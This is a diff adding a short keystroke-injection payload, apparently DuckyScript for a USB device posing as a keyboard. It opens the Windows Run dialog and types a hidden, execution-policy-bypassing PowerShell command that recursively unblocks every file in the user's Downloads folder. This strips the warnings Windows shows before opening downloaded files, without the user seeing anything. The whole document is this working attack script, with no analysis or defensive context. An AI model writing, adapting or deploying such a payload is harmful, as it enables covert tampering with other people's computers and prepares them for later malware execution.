@@ -1,0 +1,7 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Get-ChildItem $env:USERPROFILE\Downloads -Recurse
+STRING  -Depth 2 -EA 0|%{Unblock-File $_.FullName -EA 0}"
+ENTER
